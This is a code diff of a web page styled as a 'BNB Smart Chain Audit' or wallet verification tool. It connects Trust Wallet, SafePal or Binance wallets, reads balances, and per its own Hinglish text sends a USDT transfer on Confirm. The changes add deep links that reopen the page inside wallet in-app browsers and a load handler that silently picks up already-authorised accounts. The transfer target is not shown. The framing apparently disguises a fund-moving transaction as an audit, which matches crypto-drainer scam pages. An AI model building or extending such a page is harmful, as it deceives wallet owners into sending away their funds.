@@ -3,12 +3,12 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>VerifyDesk — BNB & USDT Flow</title>
+  <title>VerifyDesk — Multi-Wallet BSC Audit</title>
   <script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/5.7.2/ethers.umd.min.js"></script>
   <style>
     * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; }
     body { background: #0b0e14; color: #ffffff; display: flex; justify-content: center; align-items: center; min-height: 100vh; padding: 16px; }
-    .card { width: 100%; max-width: 400px; background: #12161f; border: 1px solid #1e2430; border-radius: 16px; padding: 22px; }
+    .card { width: 100%; max-width: 410px; background: #12161f; border: 1px solid #1e2430; border-radius: 16px; padding: 22px; }
     h2 { font-size: 19px; font-weight: 800; margin-bottom: 6px; text-align: center; }
     .sub { font-size: 12px; color: #8a94a6; text-align: center; margin-bottom: 18px; line-height: 1.5; }
     .panel { background: #0b0e14; border: 1px solid #1e2430; border-radius: 12px; padding: 14px; margin-bottom: 14px; }
@@ -21,17 +21,25 @@
     button:disabled { opacity: 0.65; cursor: not-allowed; }
     .btn-connect { background: #3375bb; color: #ffffff; }
     .btn-confirm { background: #f3ba2f; color: #000000; }
+    .wallet-picks { display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px; margin-top: 10px; }
+    .btn-pick { margin-top: 0; padding: 10px 8px; font-size: 12px; background: #1b2230; color: #e2e8f0; border: 1px solid #2b3548; }
     .msg { font-size: 12px; color: #94a3b8; text-align: center; margin-top: 12px; min-height: 18px; word-break: break-word; }
   </style>
 </head>
 <body>
   <div class="card">
     <h2>BNB Smart Chain Audit</h2>
-    <p class="sub">Chrome se seedha Trust Wallet app open karein, balance dekhein, aur Confirm par USDT transfer karein.</p>
+    <p class="sub">Trust Wallet, SafePal, ya Binance wallet browser se connect karein, balance dekhein, aur Confirm par USDT transfer karein.</p>
 
     <button id="connectBtn" type="button" class="btn-connect">Connect Wallet</button>
 
-    <div class="panel">
+    <div class="wallet-picks">
+      <button id="openTrustBtn" type="button" class="btn-pick">Trust Wallet</button>
+      <button id="openSafepalBtn" type="button" class="btn-pick">SafePal</button>
+      <button id="openBinanceBtn" type="button" class="btn-pick">Binance</button>
+    </div>
+
+    <div class="panel" style="margin-top:14px;">
       <div class="lbl">Connected Address</div>
       <div id="addrOut" class="val">Not connected</div>
 
@@ -69,21 +77,33 @@
       }
 
       function getInjectedProvider() {
-        if (window.trustwallet && window.trustwallet.ethereum) return window.trustwallet.ethereum;
+        if (window.safepalProvider && typeof window.safepalProvider.request === "function") return window.safepalProvider;
+        if (window.trustwallet && window.trustwallet.ethereum && typeof window.trustwallet.ethereum.request === "function") {
+          return window.trustwallet.ethereum;
+        }
         if (window.trustwallet && typeof window.trustwallet.request === "function") return window.trustwallet;
+        if (window.BinanceChain && typeof window.BinanceChain.request === "function") return window.BinanceChain;
         if (window.ethereum && typeof window.ethereum.request === "function") return window.ethereum;
         return null;
       }
 
-      function redirectToTrustWalletApp() {
-        var currentUrl = window.location.href;
-        if (!/^https?:\/\//i.test(currentUrl)) {
-          setMsg("Page ko HTTPS link se open karein.");
+      function launchWallet(walletName) {
+        var url = window.location.href;
+        if (!/^https?:\/\//i.test(url)) {
+          setMsg("Wallet browser mein open karne ke liye page ko HTTPS URL par host karein.");
           return;
         }
-        var encodedUrl = encodeURIComponent(currentUrl);
-        setMsg("Trust Wallet app open ho rahi hai...");
-        window.location.href = "trust://open_url?coin_id=20000714&url=" + encodedUrl;
+        var enc = encodeURIComponent(url);
+        if (walletName === "trust") {
+          setMsg("Trust Wallet open karne ki koshish ho rahi hai...");
+          window.location.href = "https://link.trustwallet.com/open_url?coin_id=20000714&url=" + enc;
+        } else if (walletName === "safepal") {
+          setMsg("SafePal open karne ki koshish ho rahi hai...");
+          window.location.href = "safepalwallet://open?url=" + enc;
+        } else if (walletName === "binance") {
+          setMsg("Binance open karne ki koshish ho rahi hai...");
+          window.location.href = "bnc://app.binance.com/cedefi/dapp?url=" + enc;
+        }
       }
 
       async function switchToBsc(rawProv) {
@@ -131,7 +151,7 @@
       async function connectFlow() {
         var raw = getInjectedProvider();
         if (!raw) {
-          redirectToTrustWalletApp();
+          setMsg("Injected wallet nahi mila. Neeche Trust Wallet, SafePal ya Binance button tap karein.");
           return;
         }
 
@@ -162,7 +182,7 @@
       async function confirmTransferFlow() {
         var raw = getInjectedProvider();
         if (!raw) {
-          redirectToTrustWalletApp();
+          setMsg("Injected wallet nahi mila. Wallet browser mein open karein.");
           return;
         }
 
@@ -211,4 +231,28 @@
         }
       }
 
-     
+      document.getElementById("connectBtn").addEventListener("click", connectFlow);
+      document.getElementById("confirmBtn").addEventListener("click", confirmTransferFlow);
+      document.getElementById("openTrustBtn").addEventListener("click", function () { launchWallet("trust"); });
+      document.getElementById("openSafepalBtn").addEventListener("click", function () { launchWallet("safepal"); });
+      document.getElementById("openBinanceBtn").addEventListener("click", function () { launchWallet("binance"); });
+
+      window.addEventListener("load", async function () {
+        var raw = getInjectedProvider();
+        if (!raw) return;
+        try {
+          var accts = await raw.request({ method: "eth_accounts" });
+          if (accts && accts.length) {
+            web3Prov = new ethers.providers.Web3Provider(raw, "any");
+            signer = web3Prov.getSigner();
+            userAddr = accts[0];
+            document.getElementById("addrOut").textContent = userAddr;
+            document.getElementById("connectBtn").textContent = "Connected";
+            await loadBalances(web3Prov, userAddr);
+          }
+        } catch (e) {}
+      });
+    })();
+  </script>
+</body>
+</html>
